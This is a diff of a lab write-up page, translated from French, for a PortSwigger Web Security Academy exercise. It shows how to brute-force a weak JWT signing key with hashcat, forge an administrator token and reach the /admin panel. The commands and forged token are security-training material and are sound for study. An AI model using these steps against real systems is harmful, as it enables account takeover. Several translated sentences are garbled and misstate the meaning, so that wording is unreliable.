@@ -1,28 +1,47 @@
 ---
+description: >-
+  JWT Authentication Bypass with a Weak Key notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: id-card
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# JWT Authentication Bypass with a Weak Key
 
-# Bypass de l’authentification JWT avec une clé faible
-
-### JWT authentication bypass via weak signing key
+### JWT Authentication Bypass via Weak Signing Key
 
 {% embed url="https://portswigger.net/web-security/jwt/lab-jwt-authentication-bypass-via-weak-signing-key" %}
 
-**Description du laboratoire**
+**Description of lab**
 
-Ce laboratoire utilise un mécanisme de session basé sur les JWT.\
-La clé secrète utilisée pour **signer et vérifier les tokens est extrêmement faible**, ce qui permet de la **bruteforcer facilement** à l’aide d’une liste de secrets courants.
+This lab uses a JWT-based session mechanism. \
+The secret key used to **sign and check tokens is extremely low**, allowing the **shrink easily** by using a list of common secrets.
 
-Objectif :
+Objective:
 
-* Retrouver la clé secrète utilisée par le serveur.
-* Forger un JWT valide avec cette clé afin d’accéder au panneau d’administration `/admin`.
-* Supprimer l’utilisateur **carlos**.
+* Find the secret key used by the server.
+*Forging a valid JWT with this key to access the `/admin` administration panel.
+* Delete user **carlos**.
 
-Identifiants fournis :\
+Provided credentials:\
 `wiener:peter`
 
-**JWT initial récupéré**
+** Initial JWT recovered**
 
 {% code overflow="wrap" %}
 ```bash
@@ -30,11 +49,11 @@ eyJraWQiOiIzY2YwN2U1OC03N2RkLTQ5MjItYThiMi03MDJjZTdlNWI2ZTAiLCJhbGciOiJIUzI1NiJ9
 ```
 {% endcode %}
 
-On observe que l’algorithme utilisé est **HS256**, donc un algorithme **symétrique** reposant sur un secret partagé.
+It is observed that the algorithm used is **HS256**, thus a **symmetric algorithm** based on a shared secret.
 
-**Bruteforce de la clé secrète**
+**Bruteforce secret key**
 
-Nous utilisons une liste de secrets JWT courants :
+We use a list of common JWT secrets:
 
 ```bash
 wget https://raw.githubusercontent.com/wallarm/jwt-secrets/refs/heads/master/jwt.secrets.list
@@ -42,7 +61,7 @@ wget https://raw.githubusercontent.com/wallarm/jwt-secrets/refs/heads/master/jwt
 
 {% embed url="https://raw.githubusercontent.com/wallarm/jwt-secrets/refs/heads/master/jwt.secrets.list" %}
 
-Puis lancement de l’attaque par force brute avec **hashcat** :
+Then launch the attack by brute force with **hashcat**:
 
 ```bash
 hashcat -a 0 jwt jwt.secrets.list
@@ -50,19 +69,19 @@ hashcat -a 0 jwt jwt.secrets.list
 
 <figure><img src="../../.gitbook/assets/image (176).png" alt=""><figcaption></figcaption></figure>
 
-Résultat :
+Outcome:
 
-* Clé secrète trouvée : **`secret1`**
+* Secret key found: **`secret1`**
 
 <figure><img src="../../.gitbook/assets/image (177).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../.gitbook/assets/image (178).png" alt=""><figcaption></figcaption></figure>
 
-**Préparation de la clé pour la signature**
+**Key preparation for signature**
 
-L’extension **JWT Editor** attend la clé au format Base64.
+The **JWT Editor** extension awaits the key in Base64 format.
 
-Encodage de la clé :
+Key encoding:
 
 ```bash
 c2VjcmV0MQ==
@@ -70,7 +89,7 @@ c2VjcmV0MQ==
 
 <figure><img src="../../.gitbook/assets/image (179).png" alt=""><figcaption></figcaption></figure>
 
-Création d’une clé symétrique dans JWT Editor :
+Creating a symmetrical key in JWT Editor:
 
 ```json
 {
@@ -82,33 +101,33 @@ Création d’une clé symétrique dans JWT Editor :
 
 <figure><img src="../../.gitbook/assets/image (180).png" alt=""><figcaption></figcaption></figure>
 
-Un identifiant de clé (`kid`) est alors généré et utilisé pour signer le token.
+A key ID (`kid`) is then generated and used to sign the token.
 
 <figure><img src="../../.gitbook/assets/image (181).png" alt=""><figcaption></figcaption></figure>
 
 **Modification du JWT**
 
-* Interception de la requête contenant le JWT.
-* Modification du champ `sub` :
-  * `wiener` → `administrator`
+* Interception of the request containing JWT.
+* Change the `sub` field:
+* `wiener` → `administrator`
 
 <figure><img src="../../.gitbook/assets/image (182).png" alt=""><figcaption></figcaption></figure>
 
-Re-signature du token avec la clé secrète trouvée
+Token re-signature with secret key found
 
 <figure><img src="../../.gitbook/assets/image (183).png" alt=""><figcaption></figcaption></figure>
 
-JWT final forgé :
+Final forged JWT:
 
 ```bash
 eyJraWQiOiI5MTVjNmE0Yy1iNzA3LTRmMmYtOTU3Ny05ODdhNWNhMzM1YjYiLCJhbGciOiJIUzI1NiJ9.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTc2NzUzNDY3MSwic3ViIjoiYWRtaW5pc3RyYXRvciJ9.8VSJ5AinItZtayGFFfgsGidQuEIcxlzY6clVk1moITQ
 ```
 
-**Résultat**
+**Result**
 
-* Le serveur accepte le JWT signé avec la clé faible.
-* Accès réussi au panneau `/admin`.
-* L’utilisateur est reconnu comme **administrateur**.
-* Le laboratoire est validé après suppression de l’utilisateur **carlos**.
+* The server accepts the JWT signed with the weak key.
+* Successful access to `/admin` panel.
+* The user is recognized as ** administrator**.
+* The lab is validated after removal of the user **carlos**.
 
 <figure><img src="../../.gitbook/assets/image (184).png" alt=""><figcaption></figcaption></figure>
